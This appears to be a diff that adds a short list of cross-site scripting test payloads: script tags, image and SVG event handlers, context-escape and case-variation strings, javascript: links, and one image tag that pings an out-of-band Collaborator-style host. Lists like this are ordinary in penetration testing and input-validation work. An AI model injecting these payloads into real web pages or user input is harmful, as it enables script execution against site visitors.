@@ -1,0 +1,20 @@
+"<script>alert(1)</script>" #baseline
+
+"<img src=x onerror=alert(1)>"    #event handler injection
+"<img src=x onerror=alert(1)>"
+"<svg onload=alert(1)>"
+
+"\"><img src=x onerror=alert(1)>" # context escape
+
+"<ScRiPt>alert(1)</ScRiPt>"
+
+"&lt;img src=x onerror=alert(1)&gt;"
+
+"<a href=\"javascript:alert(1)\">click</a>"
+
+
+"</pre><img src=x onerror=alert(1)>"
+<pre>USER_INPUT</pre>
+
+"<img src=https://your-collaborator.oastify.com/test>"
+"<iframe src=javascript:alert(1)>"
